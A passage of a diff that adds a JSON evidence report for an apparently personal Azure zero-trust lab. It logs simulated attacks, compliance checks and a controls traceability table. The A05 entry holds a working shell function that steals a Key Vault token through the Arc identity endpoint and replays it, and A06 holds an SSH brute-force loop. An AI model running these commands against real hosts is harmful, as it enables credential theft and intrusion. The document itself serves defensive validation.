+     "move": "First run: the probe expected 403 on the ARM list call and got 200",
+     "result": "FAIL cannot touch the Azure control plane",
+     "verdict": "fail",
+     "evidence": "EVD-013",
+     "file": "EVD-013-attacks-20261028T142641.txt",
+     "recorded": "2026-10-28 14:26:41 (laptop local time, from the transcript's file name)",
+     "excerpt": "FAIL cannot touch the Azure control plane  (expected 'arm_list_rgs http=403', observed: PROBE imds_token http=200",
+     "excerpt_sha256": "18c7cfd4e05cd5d1b6764a31e630a16770ef9c13b8a6985f3a8dbf2b98d35e77",
+     "note": "F-006: a test bug (ARM filters list results); the probe was fixed to count items and an Owner-escalation probe was added"
+    }
+   ]
+  },
+  {
+   "id": "A05",
+   "title": "Steal the token and replay it from another machine",
+   "attacker_starts_as": "root, then the laptop",
+   "attck": "T1528, T1550.001",
+   "threat": "T02",
+   "controls": [
+    "SC-7",
+    "AU-6"
+   ],
+   "command": {
+    "source": "attacks/run-attacks.sh",
+    "function": "a05",
+    "text": "a05() {\n  banner \"A05 Token theft & replay from another machine\" \\\n    \"ATT&CK T1528, T1550.001 · threat T02 · control SC-7 · expect: works from the SAME public IP (finding), fails elsewhere\"\n  tok=$(as ztadmin 'sudo bash -c '\"'\"'R=$(curl -s -D - -o /dev/null -H Metadata:true \"http://localhost:40342/metadata/identity/oauth2/token?api-version=2020-06-01&resource=https://vault.azure.net\" | grep -i ^WWW-Authenticate | sed \"s/.*realm=//\" | tr -d \"\\r\"); curl -s -H Metadata:true -H \"Authorization: Basic $(cat $R)\" \"http://localhost:40342/metadata/identity/oauth2/token?api-version=2020-06-01&resource=https://vault.azure.net\"'\"'\"'' \\\n        | \"$PY\" -c 'import sys,json; print(json.load(sys.stdin)[\"access_token\"])')\n  echo \"stolen token: ${tok:0:12}… (len ${#tok}) — exfiltrated to the laptop\"\n  code=$(curl -s -o \"$DEVNULL\" -w '%{http_code}' -H \"Authorization: Bearer $tok\" \"${OUT_keyVaultUri%/}/secrets/$OUT_appSecretName?api-version=7.4\")\n  echo \"replay from laptop (same home public IP as the VM): http=$code\"\n  if [[ \"$code\" == \"200\" ]]; then\n    warn \"FINDING (expected): IP allow-list cannot tell the VM from other devices behind the same home NAT -> RISK-08\"\n  fi\n  code2=$(curl -s -o \"$DEVNULL\" -w '%{http_code}' -H \"Authorization: Bearer $tok\" \"${OUT_keyVaultUri%/}/secrets/$OUT_decoySecretName?api-version=7.4\")\n  check \"stolen token still cannot read the decoy\" \"403\" \"$code2\"\n  echo \"Manual: paste the token into Azure Cloud Shell and repeat -> expect 403 ForbiddenByFirewall.\"\n  echo \"Detection: queries/kv-secret-reads-by-identity.kql shows the read with CallerIPAddress + identity oid.\"\n}\n"
+   },
+   "steps": [
+    {
+     "move": "Replay the stolen token from the laptop (same home public IP as the VM)",
+     "result": "http=200",
+     "verdict": "finding",
+     "evidence": "EVD-013",
+     "file": "EVD-013-attacks-20261028T143445.txt",
+     "recorded": "2026-10-28 14:34:45 (laptop local time, from the transcript's file name)",
+     "excerpt": "replay from laptop (same home public IP as the VM): http=200\nWARN FINDING (expected): IP allow-list cannot tell the VM from other devices behind the same home NAT -> RISK-08",
+     "excerpt_sha256": "96a68f84c760c77371f7cea86a04c68f329ec69dcae0c0f468cc96766a9f8140",
+     "note": "RISK-08, accepted: behind a home NAT the vault's IP allow-list cannot tell the VM from other devices"
+    },
+    {
+     "move": "Use the stolen token on the decoy secret",
+     "result": "still cannot read the decoy",
+     "verdict": "held",
+     "evidence": "EVD-013",
+     "file": "EVD-013-attacks-20261028T143445.txt",
+     "recorded": "2026-10-28 14:34:45 (laptop local time, from the transcript's file name)",
+     "excerpt": "PASS stolen token still cannot read the decoy",
+     "excerpt_sha256": "6fcee2eb809d58975348bf9960ca500c29bb45fdafbe91fe58693d1e2015031c"
+    }
+   ],
+   "history": []
+  },
+  {
+   "id": "A06",
+   "title": "SSH brute force and unknown keys",
+   "attacker_starts_as": "laptop on the lab network",
+   "attck": "T1110",
+   "threat": "T11",
+   "controls": [
+    "AC-7",
+    "IA-2"
+   ],
+   "command": {
+    "source": "attacks/run-attacks.sh",
+    "function": "a06",
+    "text": "a06() {\n  banner \"A06 SSH brute force from the lab network (runs last: it bans the laptop for 2 min)\"     \"ATT&CK T1110 · threat T11 · controls AC-7, IA-2 · expect: password + unknown keys refused, fail2ban bans source\"\n  [[ -f \"$STATE/vbox/attacker_key\" ]] || ssh-keygen -t ed25519 -N \"\" -q -f \"$STATE/vbox/attacker_key\"\n  check \"password authentication is not even offered\" \"Permission denied (publickey)\"     \"$(ssh -o PreferredAuthentications=password -o PubkeyAuthentication=no -o BatchMode=yes -o ConnectTimeout=5 -o UserKnownHostsFile=.state/vbox/known_hosts intern@$VM_IP true 2>&1 || true)\"\n  for u in root admin intern ztadmin ubuntu; do   # each attempt is EXPECTED to fail\n    ssh -i \"$STATE/vbox/attacker_key\" -o IdentitiesOnly=yes -o BatchMode=yes -o ConnectTimeout=5         -o UserKnownHostsFile=.state/vbox/known_hosts \"$u@$VM_IP\" true 2>&1 | tail -1 || true\n  done\n  out=$(ssh -i \"$KEY\" -o BatchMode=yes -o ConnectTimeout=5 -o UserKnownHostsFile=.state/vbox/known_hosts \"ztadmin@$VM_IP\" true 2>&1 || true)\n  check \"fail2ban now blocks the attacker IP (even with a valid key)\" \"\" \"$out\"\n  [[ -n \"$out\" ]] && pass \"banned: '$out'\" || warn \"not banned (check: sudo fail2ban-client status sshd)\"\n  echo \"waiting 130s for the 2-minute ban to expire...\"; sleep 130\n  out=$(as ztadmin \"sudo fail2ban-client status sshd | grep -E 'Total failed|Total banned'\")\n  echo \"$out\"\n  check \"ban was recorded by fail2ban\" \"Total banned\" \"$out\"\n}\n"
+   },
+   "steps": [
+    {
+     "move": "Try a password login",
+     "result": "password authentication is not even offered",
+     "verdict": "held",
+     "evidence": "EVD-013",
+     "file": "EVD-013-attacks-20261028T143445.txt",
+     "recorded": "2026-10-28 14:34:45 (laptop local time, from the transcript's file name)",
+     "excerpt": "PASS password authentication is not even offered",
+     "excerpt_sha256": "3ff9bfe78d3be743a82e7ab85b59dc7e7666067d80f0b677dad5c42a5bfc8234"
+    },
+    {
+     "move": "Try unknown keys as root, admin, intern; then a valid key",
+     "result": "fail2ban now blocks the attacker IP",
+     "verdict": "held",
+     "evidence": "EVD-013",
+     "file": "EVD-013-attacks-20261028T143445.txt",
+     "recorded": "2026-10-28 14:34:45 (laptop local time, from the transcript's file name)",
+     "excerpt": "root@<redacted:ip>: Permission denied (publickey).\nadmin@<redacted:ip>: Permission denied (publickey).\nintern@<redacted:ip>: Permission denied (publickey).\nConnection reset by <redacted:ip> port 22\nssh: connect to host <redacted:ip> port 22: Connection timed out\nPASS fail2ban now blocks the attacker IP (even with a valid key)\nPASS banned: 'ssh: connect to host <redacted:ip> port 22: Connection timed out'",
+     "excerpt_sha256": "fc3f7c77eb91974fca4f35b4fa4ef1d9bf188344b0b4405acc48fcdf0a91da3d"
+    },
+    {
+     "move": "Ask fail2ban what it recorded",
+     "result": "Total banned:\t2",
+     "verdict": "held",
+     "evidence": "EVD-013",
+     "file": "EVD-013-attacks-20261028T143445.txt",
+     "recorded": "2026-10-28 14:34:45 (laptop local time, from the transcript's file name)",
+     "excerpt": "|  |- Total failed:\t9\n   |- Total banned:\t2\nPASS ban was recorded by fail2ban",
+     "excerpt_sha256": "35808bf7b693d6b61de50228afbb3cb363cfc6be2f424e5d34ff408ac76aaf29"
+    }
+   ],
+   "history": []
+  },
+  {
+   "id": "A07",
+   "title": "Local privilege escalation attempts by the insider",
+   "attacker_starts_as": "intern",
+   "attck": "T1548.003, T1098",
+   "threat": "T16",
+   "controls": [
+    "AC-6",
+    "AU-12"
+   ],
+   "command": {
+    "source": "attacks/run-attacks.sh",
+    "function": "a07",
+    "text": "a07() {\n  banner \"A07 Local privilege escalation attempts by the insider\" \\\n    \"ATT&CK T1548.003, T1098 · threat T16 · controls AC-6, AU-12 · expect: denied and audited\"\n  out=$(as intern 'sudo -n true 2>&1; echo \"---\"; groups; echo \"---\"; ls -l /var/opt/azcmagent/tokens 2>&1 | head -3')\n  echo \"$out\"\n  check \"no sudo for intern\" \"password is required\" \"$out\"\n  audit=$(as ztadmin \"sudo ausearch --input-logs -k access_denied -ua intern -ts today -i 2>/dev/null | grep -c 'azcmagent/tokens' || true\")\n  echo \"auditd 'access_denied' records of intern hitting Arc's token dir today: $audit\"\n  [[ \"${audit:-0}\" -ge 1 ]] && pass \"attempts were audited (AU-12)\" || warn \"no audit hit (run a01 first)\"\n}\n"
+   },
+   "steps": [
+    {
+     "move": "sudo, groups, list the Arc token directory",
+     "result": "sudo: a password is required",
+     "verdict": "held",
+     "evidence": "EVD-013",
+     "file": "EVD-013-attacks-20261028T143827.txt",
+     "recorded": "2026-10-28 14:38:27 (laptop local time, from the transcript's file name)",
+     "excerpt": "### A07 Local privilege escalation attempts by the insider\nATT&CK T1548.003, T1098 · threat T16 · controls AC-6, AU-12 · expect: denied and audited\nsudo: a password is required\n---\nintern\n---\nls: cannot open directory '/var/opt/azcmagent/tokens': Permission denied\nPASS no sudo for intern",
+     "excerpt_sha256": "942703dafaa45837869305b9d304ccff24140c136890bf70639c8a4b3f5efdf7"
+    },
+    {
+     "move": "Were the attempts audited?",
+     "result": "today: 6",
+     "verdict": "held",
+     "evidence": "EVD-013",
+     "file": "EVD-013-attacks-20261028T143827.txt",
+     "recorded": "2026-10-28 14:38:27 (laptop local time, from the transcript's file name)",
+     "excerpt": "auditd 'access_denied' records of intern hitting Arc's token dir today: 6\nPASS attempts were audited (AU-12)",
+     "excerpt_sha256": "771ba630e8b287e1a32409f13cef19ecd20e3e22ed93970ff73447ec764f3879"
+    }
+   ],
+   "history": [
+    {
+     "move": "Earlier run: no audit record yet",
+     "result": "today: 0",
+     "verdict": "fail",
+     "evidence": "EVD-013",
+     "file": "EVD-013-attacks-20261028T143445.txt",
+     "recorded": "2026-10-28 14:34:45 (laptop local time, from the transcript's file name)",
+     "excerpt": "auditd 'access_denied' records of intern hitting Arc's token dir today: 0\nWARN no audit hit (run a01 first)",
+     "excerpt_sha256": "d6a369a9b9f11e17cbc6235a46a6e236e1af0ba44b1aef062bf8aa852f50c63e",
+     "note": "F-007: the auditd watch could not see denied traversal and ausearch read stdin; fixed with the CIS EACCES rule and --input-logs"
+    }
+   ]
+  }
+ ],
+ "checks": [
+  {
+   "move": "Template builds and lints clean",
+   "result": "lint OK (0 errors)",
+   "verdict": "held",
+   "evidence": "EVD-001",
+   "file": "EVD-001-bicep-build.txt",
+   "recorded": "2026-10-28",
+   "excerpt": "main.bicep: build OK\n\nmain.bicep: lint OK (0 errors)",
+   "excerpt_sha256": "20747c76535961248f00088d69f08766795427ced00dabc563e221f958d3c33c"
+  },
+  {
+   "move": "pytest: design, hygiene, traceability and SSRF-guard tests",
+   "result": "43 passed",
+   "verdict": "held",
+   "evidence": "EVD-002",
+   "file": "EVD-002-pytest.txt",
+   "recorded": "2026-10-28",
+   "excerpt": "43 passed in 11.12s",
+   "excerpt_sha256": "dc053e7606b1b6fd780b53d0928971f44825bf727673a998cf88c467f0cfbd01"
+  },
+  {
+   "move": "Checkov on the compiled template",
+   "result": "Passed checks: 20, Failed checks: 0",
+   "verdict": "held",
+   "evidence": "EVD-003",
+   "file": "EVD-003-iac-and-secret-scan.txt",
+   "recorded": "2026-10-28",
+   "excerpt": "Passed checks: 20, Failed checks: 0, Skipped checks: 0",
+   "excerpt_sha256": "d83352cf5b660c2a1fec7980d86c53bf60c2a5f37dd51ec0046f46e7b066db9c"
+  },
+  {
+   "move": "Control-plane verify run (02-verify.sh)",
+   "result": "ALL CHECKS PASSED",
+   "verdict": "held",
+   "evidence": "EVD-007",
+   "file": "EVD-007-verify-run.txt",
+   "recorded": "2026-10-28",
+   "excerpt": "==> C1  Workload identity has exactly one role assignment, scoped to one secret  (AC-6, AC-3)\nPASS 1 assignment\nPASS role = Key Vault Secrets User\nPASS scope = single secret (app-db-password)\n\n==> C2  No privileged roles anywhere for the workload  (AC-6, AC-6(10))\nPASS no Owner/Contributor/UAA/RBAC Admin/KV Admin/Officer\n\n==> C3  Key Vault hardening  (SC-7, SC-28, CP-10, CM-7)\nPASS RBAC permission model\nPASS soft delete\nPASS purge protection\nPASS firewall default = Deny\nPASS no trusted-service bypass\nPASS no legacy access policies\nPASS enabledForDeployment disabled\nPASS enabledForTemplateDeployment disabled\nPASS enabledForDiskEncryption disabled\n\n==> C4  Secrets expire  (IA-5(1)-style rotation hygiene)\nPASS app-db-password expires 2027-01-26T19:01:47+00:00\nPASS unrelated-team-secret expires 2027-01-26T19:01:47+00:00\n\n==> C5  Audit logging is on  (AU-2, AU-12)\nPASS Key Vault AuditEvent -> Log Analytics\nPASS Activity Log -> Log Analytics\n\n==> C6  Network: firewall blocks callers outside the allow-list  (SC-7)\nManual check (Cloud Shell has a different IP than your laptop):\n  az keyvault secret show --vault-name <redacted:vault-name> -n app-db-password   # expect ForbiddenByFirewall\nWARN No probe VM (DEPLOY_WORKLOAD=false). Data-plane tests C7/C8 skipped.\n\nALL CHECKS PASSED",
+   "excerpt_sha256": "f2761c9f6d6d5bf8de6f76252c8345a2fa67a8682d480fb5f9657357fd8054f9"
+  },
+  {
+   "move": "KQL: denied vault calls by identity and IP",
+   "result": "\"Attempts\": \"10\"",
+   "verdict": "held",
+   "evidence": "EVD-009",
+   "file": "EVD-009-kql-kv-denied-access.json",
+   "recorded": "2026-10-28",
+   "excerpt": "[\n  {\n    \"Attempts\": \"10\",\n    \"CallerIPAddress\": \"<ADMIN_PUBLIC_IP>\",\n    \"CallerObjectId\": \"<ARC_SERVER_PRINCIPAL_ID>\",\n    \"FirstSeen\": \"2026-10-28T19:31:29.4809217Z\",\n    \"LastSeen\": \"2026-10-28T19:34:59.9572019Z\",\n    \"Operations\": \"[\\\"SecretDelete\\\",\\\"SecretSet\\\",\\\"SecretGet\\\",\\\"SecretList\\\"]\",\n    \"ResultSignature\": \"Forbidden\",\n    \"TableName\": \"PrimaryResult\"\n  },\n  {\n    \"Attempts\": \"1\",\n    \"CallerIPAddress\": \"<ADMIN_PUBLIC_IP>\",\n    \"CallerObjectId\": \"\",\n    \"FirstSeen\": \"2026-10-28T23:14:35.3973105Z\",\n    \"LastSeen\": \"2026-10-28T23:14:35.3973105Z\",\n    \"Operations\": \"[\\\"Authentication\\\"]\",\n    \"ResultSignature\": \"Unauthorized\",\n    \"TableName\": \"PrimaryResult\"\n  }\n]",
+   "excerpt_sha256": "c6c59f8bebcf16813e999350742716ccc5ea6c6b7e56ddcafbd42e6988a5f773"
+  },
+  {
+   "move": "OIDC trust: GitHub lab environment only",
+   "result": ":environment:lab",
+   "verdict": "held",
+   "evidence": "EVD-010",
+   "file": "EVD-010-federated-credential.json",
+   "recorded": "2026-10-28",
+   "excerpt": "[\n  {\n    \"audiences\": [\n      \"api://AzureADTokenExchange\"\n    ],\n    \"description\": \"GitHub Actions deployments from the protected 'lab' environment only (immutable repo/owner ids)\",\n    \"id\": \"<GUID>\",\n    \"issuer\": \"https://token.actions.githubusercontent.com\",\n    \"name\": \"github-lab-environment\",\n    \"subject\": \"repo:Saivignesh-1177@<redacted:github-id>/azure-iam-zero-trust-lab@<redacted:github-id>:environment:lab\"\n  }\n]",
+   "excerpt_sha256": "ed9a8a103f5b60cb582537f115c38f91b7bed76341f23c7e9f442a6035f65887"
+  },
+  {
+   "move": "Pipeline identity: client secrets",
+   "result": "[]",
+   "verdict": "held",
+   "evidence": "EVD-010",
+   "file": "EVD-010c-ci-client-secrets-should-be-empty.json",
+   "recorded": "2026-10-28",
+   "excerpt": "[]",
+   "excerpt_sha256": "4f53cda18c2baa0c0354bb5f9a3ecbe5ed12ab4d8e11ba873c2f11161202b945"
+  },
+  {
+   "move": "Pipeline role: RBAC admin limited by an ABAC condition to Key Vault Secrets User",
+   "result": "4633458b-17de-408a-b874-0445c86b69e6",
+   "verdict": "held",
+   "evidence": "EVD-010",
+   "file": "EVD-010b-ci-role-assignments.json",
+   "recorded": "2026-10-28",
+   "excerpt": "[\n  {\n    \"condition\": null,\n    \"role\": \"Contributor\",\n    \"scope\": \"/subscriptions/<SUBSCRIPTION_ID>/resourceGroups/rg-sc500-iam-zt-lab\"\n  },\n  {\n    \"condition\": \"((!(ActionMatches{'Microsoft.Authorization/roleAssignments/write'})) OR (@Request[Microsoft.Authorization/roleAssignments:RoleDefinitionId] ForAnyOfAnyValues:GuidEquals {4633458b-17de-408a-b874-0445c86b69e6})) AND ((!(ActionMatches{'Microsoft.Authorization/roleAssignments/delete'})) OR (@Resource[Microsoft.Authorization/roleAssignments:RoleDefinitionId] ForAnyOfAnyValues:GuidEquals {4633458b-17de-408a-b874-0445c86b69e6}))\",\n    \"role\": \"Role Based Access Control Administrator\",\n    \"scope\": \"/subscriptions/<SUBSCRIPTION_ID>/resourceGroups/rg-sc500-iam-zt-lab\"\n  }\n]",
+   "excerpt_sha256": "4174053925ac966d776f30110a88b054e6d72bf6c5c9a1a3f3ffc42867943153"
+  },
+  {
+   "move": "Secretless deploy run",
+   "result": "Attempt 1: Azure login FAILED closed - AADSTS700213",
+   "verdict": "held",
+   "evidence": "EVD-010",
+   "file": "EVD-010d-pipeline-deploy-run.txt",
+   "recorded": "2026-10-28",
+   "excerpt": "GitHub Actions run 40770880427 (deploy-lab, main) - 2026-10-28\nconclusion: success\n  success\tSet up job\n  success\tRun actions/checkout@v4\n  success\tAzure login (OIDC, no secret)\n  success\tBuild parameters\n  success\tWhat-if (change preview; resource IDs only so the public log stays clean)\n  success\tDeploy\n  success\tPost Azure login (OIDC, no secret)\n  success\tPost Run actions/checkout@v4\n  success\tComplete job\n\nAttempt 1: Azure login FAILED closed - AADSTS700213 (subject mismatch, finding F-011)\nAttempt 2 (after trust fix + human approval of environment 'lab'): SUCCESS\n\nDeployer recorded in Azure Activity Log: service principal gh-oidc-azure-iam-zero-trust-lab\nPublic log leak check: subscription/tenant/app id/IP = 0 occurrences; GitHub-masked values = 11\nSecret rotated by the deploy; on-prem app served the new value (hash matches admin side)\nArc server role after deploy: Key Vault Secrets User (unchanged)",
+   "excerpt_sha256": "207a2db45fe3d317ca691cab7defe5fc313ed532e4ce57c5d14d9831101671c0"
+  },
+  {
+   "move": "Defender CSPM recommendations for the resource group",
+   "result": "RISK-01 (accepted: Private Endpoint not free)",
+   "verdict": "recorded",
+   "evidence": "EVD-012",
+   "file": "EVD-012-defender-recommendations.txt",
+   "recorded": "2026-10-28",
+   "excerpt": "Microsoft cloud security benchmark (SecurityCenterBuiltIn, default subscription assignment)\nNon-compliant items for rg-sc500-iam-zt-lab on 2026-10-28:\n\nmachines  Authentication to Linux machines should require SSH keys            -> F-010: no Guest Configuration data (monitor mode); on-box sshd -T shows passwordauthentication no\nmachines  Linux machines should meet requirements for the Azure compute security baseline -> F-010: no Guest Configuration data (RISK-09)\nmachines  SQL servers on machines should have vulnerability findings resolved -> N/A: no SQL Server installed (no data)\nmachines  System updates should be installed on your machines (Update Center) -> RISK-09: patched by unattended-upgrades, invisible in monitor mode\nmachines  Machines should be configured to periodically check for missing system updates -> RISK-09: same\nvaults    Azure Key Vaults should use private link                             -> RISK-01 (accepted: Private Endpoint not free)\n\nGuest Configuration assignments reported for zt-app-01: 0 (verified via ARM API)",
+   "excerpt_sha256": "0d2c788eecba9495b81d7bd309fc725965c52bf9fceffd5c1162c66fb6b39d1f"
+  }
+ ],
+ "counted": {
+  "policy_states_EVD-008": {
+   "compliant": 10,
+   "noncompliant": 8,
+   "rows": 18
+  },
+  "verify_pass_lines_EVD-007": 17
+ },
+ "traceability": {
+  "csv": "Control ID,Control Name,Implementation,Validation,Evidence ID,Threat IDs,Status\nAC-2,Account Management,One dedicated user-assigned managed identity per workload; lifecycle owned by Bicep and removed by teardown,02-verify.sh C1; test_workload_uses_user_assigned_managed_identity,EVD-004,T03,Implemented\nAC-3,Access Enforcement,Key Vault uses the Azure RBAC permission model only (no access policies),02-verify.sh C3; probes read_app_secret=200 read_decoy_secret=403,EVD-005;EVD-007,T03;T05,Implemented\nAC-6,Least Privilege,Key Vault Secrets User scoped to a single secret (app-db-password),02-verify.sh C1-C2; test_workload_role_is_scoped_to_a_single_secret,EVD-004;EVD-007,T03;T04;T16,Implemented\nAC-6(1),Authorize Access to Security Functions,Admin gets Key Vault Secrets Officer on one vault; pipeline RBAC Administrator constrained by ABAC condition to Secrets User,test_admin_role_is_vault_scoped_and_optional; 05-oidc-github.sh,EVD-004;EVD-010,T04;T15,Implemented\nAC-6(9),Log Use of Privileged Functions,Subscription Activity Log to Log Analytics plus activity-log alerts on role assignment write/delete,rbac-changes.kql; test_tamper_alerts_cover_escalation_destruction_and_blinding,EVD-006;EVD-009,T04;T07,Implemented\nAC-6(10),Prohibit Non-privileged Users from Executing Privileged Functions,Workload cannot list/write/delete secrets or call ARM/Graph,probes list_secrets write_secret delete_secret arm_list_rgs graph_list_users all denied,EVD-007,T03;T06,Implemented\nAC-7,Unsuccessful Logon Attempts,fail2ban on the on-prem server bans a source after 3 failed SSH attempts; password auth disabled,attacks/run-attacks.sh a06,EVD-013,T11,Implemented\nAU-2,Event Logging,Key Vault AuditEvent category enabled,02-verify.sh C5; test_key_vault_audit_logs_go_to_log_analytics,EVD-006,T08,Implemented\nAU-6,Audit Record Review and Analysis,KQL hunts for secret reads denied calls unexpected networks RBAC and logging changes,04-evidence.sh runs queries/*.kql,EVD-009,T02;T08,Implemented\nAU-9,Protection of Audit Information,Logs stored in a separate workspace the workload has no rights to; alert on diagnostic-setting deletion,logging-and-vault-tampering.kql,EVD-006;EVD-009,T07,Implemented\nAU-12,Audit Record Generation,Diagnostic settings deployed by IaC for the vault and the subscription Activity Log; auditd on the on-prem server records denied access to Arc key files and sudoers changes,02-verify.sh C5; attacks a07,EVD-006;EVD-013,T08;T16,Implemented\nCA-7,Continuous Monitoring,Azure Policy audit assignments and CI on every push,03-policy.sh report; GitHub Actions ci.yml,EVD-008;EVD-003,T14,Implemented\nCM-2,Baseline Configuration,infra/main.bicep is the single source of truth; what-if before every deploy,CI bicep build and lint; 01-deploy.sh what-if,EVD-001,T14,Implemented\nCM-6,Configuration Settings,Built-in Azure Policy audits for RBAC model purge protection expiry logging firewall,03-policy.sh,EVD-008,T13;T14,Implemented\nCM-7,Least Functionality,Vault deployment/template/disk-encryption integrations disabled; no public IP; deny-all inbound; Arc agent in monitor mode; app sandboxed by systemd,test_key_vault_least_functionality; test_no_public_ip_anywhere; azcmagent config list,EVD-005;EVD-013,T11;T18,Implemented\nCP-10,System Recovery and Reconstitution,Soft delete (7 days) and purge protection on the vault,test_key_vault_is_recoverable; 02-verify.sh C3,EVD-005,T06,Implemented\nIA-2,Identification and Authentication (Organizational Users),Admin signs in with Entra ID with MFA enforced by security defaults,Manual: Entra admin center screenshot,EVD-011,T15,Partially implemented (no Conditional Access/PIM on free tier)\nIA-4,Identifier Management,Unique per-lab names from a suffix; workload identified by its own principal ID,02-verify.sh C1,EVD-004,T03,Implemented\nIA-5,Authenticator Management,No static credentials: MI tokens are platform-rotated; CI uses OIDC; secrets expire in 90 days,test_secrets_expire_and_have_content_type; 05-oidc-github.sh credential check,EVD-002;EVD-010,T01;T09;T13,Implemented\nIA-5(7),No Embedded Unencrypted Static Authenticators,Secret values are generated secure parameters; Gitleaks and hygiene tests on every push,test_no_credentials_in_repository; CI Gitleaks,EVD-003,T01,Implemented\nIA-9,Service Identification and Authentication,Cloud workload uses its managed identity via IMDS; on-prem server uses its Azure Arc identity via HIMDS challenge-response,probe imds_token=200 read_app_secret=200; attacks a04,EVD-007;EVD-013,T01;T02;T16,Implemented\nIR-4,Incident Handling,Runbook for suspected token theft unexpected secret access and RBAC tampering,docs/incident-runbook.md tabletop,EVD-009,T02;T04;T07,Documented\nRA-3,Risk Assessment,STRIDE threat model with risk scoring and residual risk register,threat-model.md; test_traceability.py,EVD-002,T01;T15,Implemented\nRA-5,Vulnerability Monitoring and Scanning,Checkov IaC scan in CI; Defender for Cloud foundational CSPM,CI checkov job; 03-policy.sh report,EVD-003;EVD-012,T14,Implemented\nSA-11,Developer Testing and Evaluation,Automated design tests on the compiled ARM template plus mutation check,pytest in CI,EVD-002,T14,Implemented\nSC-7,Boundary Protection,Vault firewall default Deny with IP and VNet rules; NSG deny inbound and Internet egress,test_key_vault_firewall_default_deny; probe internet_egress=000,EVD-005;EVD-007,T05;T11;T12,Implemented (RISK-01 RISK-02 accepted)\nSC-8,Transmission Confidentiality and Integrity,Key Vault and IMDS-token flows use TLS 1.2+ (platform enforced),Inherited from Azure,EVD-007,T05,Inherited\nSC-28,Protection of Information at Rest,Secrets stored encrypted in Key Vault; VM disks platform-encrypted,02-verify.sh C3,EVD-005,T05,Implemented (RISK-04 accepted)\nSI-10,Information Input Validation,SSRF-prone fetch endpoint disabled by default; Arc identity endpoint requires a header an SSRF cannot set,attacks/run-attacks.sh a03,EVD-013,T17,Implemented (finding tracked in lab journal)\nSI-4,System Monitoring,Activity-log alerts for RBAC vault and diagnostic-setting changes; KQL hunts,Alert rules in main.bicep; queries/*.kql,EVD-009,T02;T04;T06;T07,Implemented\nSR-3,Supply Chain Controls and Processes,Dependabot for GitHub Actions and pip; deploy restricted to protected environment,.github/dependabot.yml; test_deploy_uses_oidc_manual_trigger_and_environment,EVD-002,T10,Implemented\n",
+  "csv_sha256": "35ac88d4bd7460014f97f2fd2ddb7589cea5d953f8e8825e5c4b581c44fc3e92",
+  "threat_ids": [
+   "T01",
+   "T02",
+   "T03",
+   "T04",
+   "T05",
+   "T06",
+   "T07",
+   "T08",
+   "T09",
+   "T10",
+   "T11",
+   "T12",
+   "T13",
+   "T14",
+   "T15",
+   "T16",
+   "T17",
+   "T18"
+  ],
+  "threat_model_sha256": "9ee6bf3bf581882b5b7c82f1266c0237c4f2f745c84fc070001ce4d085af6c68",
+  "evidence_ids": [
+   "EVD-001",
+   "EVD-002",
+   "EVD-003",
+   "EVD-004",
+   "EVD-005",
+   "EVD-006",
+   "EVD-007",
+   "EVD-008",
+   "EVD-009",
+   "EVD-010",
+   "EVD-011",
+   "EVD-012",
+   "EVD-013"
+  ],
+  "evidence_readme_sha256": "1a5bad841525b3a603f317419cc61be0005892619098906e5eb2d7ee576509a2",
+  "tests": [
+   {
+    "file": "tests/test_design.py",
+    "name": "test_workload_uses_user_assigned_managed_identity",
+    "cases": 1,
+    "file_sha256": "0ce97907ccc724ee2df2b1ae0c01800c43c77d18922c9bfbca59d7d51e75ca2b"
+   },
+   {
+    "file": "tests/test_design.py",
+    "name": "test_no_privileged_role_is_ever_assigned",
+    "cases": 1,
+    "file_sha256": "0ce97907ccc724ee2df2b1ae0c01800c43c77d18922c9bfbca59d7d51e75ca2b"
+   },
+   {
+    "file": "tests/test_design.py",
+    "name": "test_only_expected_key_vault_roles",
+    "cases": 1,
+    "file_sha256": "0ce97907ccc724ee2df2b1ae0c01800c43c77d18922c9bfbca59d7d51e75ca2b"
+   },
+   {
+    "file": "tests/test_design.py",
+    "name": "test_workload_role_is_scoped_to_a_single_secret",
+    "cases": 1,
+    "file_sha256": "0ce97907ccc724ee2df2b1ae0c01800c43c77d18922c9bfbca59d7d51e75ca2b"
+   },
+   {
+    "file": "tests/test_design.py",
+    "name": "test_admin_role_is_vault_scoped_and_optional",
+    "cases": 1,
+    "file_sha256": "0ce97907ccc724ee2df2b1ae0c01800c43c77d18922c9bfbca59d7d51e75ca2b"
+   },
+   {
+    "file": "tests/test_design.py",
+    "name": "test_key_vault_uses_rbac_not_access_policies",
+    "cases": 1,
+    "file_sha256": "0ce97907ccc724ee2df2b1ae0c01800c43c77d18922c9bfbca59d7d51e75ca2b"
+   },
+   {
+    "file": "tests/test_design.py",
+    "name": "test_key_vault_is_recoverable",
+    "cases": 1,
+    "file_sha256": "0ce97907ccc724ee2df2b1ae0c01800c43c77d18922c9bfbca59d7d51e75ca2b"
+   },
+   {
+    "file": "tests/test_design.py",
+    "name": "test_key_vault_firewall_default_deny",
+    "cases": 1,
+    "file_sha256": "0ce97907ccc724ee2df2b1ae0c01800c43c77d18922c9bfbca59d7d51e75ca2b"
+   },
+   {
+    "file": "tests/test_design.py",
+    "name": "test_key_vault_least_functionality",
+    "cases": 1,
+    "file_sha256": "0ce97907ccc724ee2df2b1ae0c01800c43c77d18922c9bfbca59d7d51e75ca2b"
+   },
+   {
+    "file": "tests/test_design.py",
+    "name": "test_secrets_expire_and_have_content_type",
+    "cases": 1,
+    "file_sha256": "0ce97907ccc724ee2df2b1ae0c01800c43c77d18922c9bfbca59d7d51e75ca2b"
+   },
+   {
+    "file": "tests/test_design.py",
+    "name": "test_secret_values_come_from_secure_parameters",
+    "cases": 1,
+    "file_sha256": "0ce97907ccc724ee2df2b1ae0c01800c43c77d18922c9bfbca59d7d51e75ca2b"
+   },
+   {
+    "file": "tests/test_design.py",
+    "name": "test_outputs_never_expose_secret_values",
+    "cases": 1,
+    "file_sha256": "0ce97907ccc724ee2df2b1ae0c01800c43c77d18922c9bfbca59d7d51e75ca2b"
+   },
+   {
+    "file": "tests/test_design.py",
+    "name": "test_key_vault_audit_logs_go_to_log_analytics",
+    "cases": 1,
+    "file_sha256": "0ce97907ccc724ee2df2b1ae0c01800c43c77d18922c9bfbca59d7d51e75ca2b"
+   },
+   {
+    "file": "tests/test_design.py",
+    "name": "test_tamper_alerts_cover_escalation_destruction_and_blinding",
+    "cases": 1,
+    "file_sha256": "0ce97907ccc724ee2df2b1ae0c01800c43c77d18922c9bfbca59d7d51e75ca2b"
+   },
+   {
+    "file": "tests/test_design.py",
+    "name": "test_log_ingestion_is_capped_for_free_tier",
+    "cases": 1,
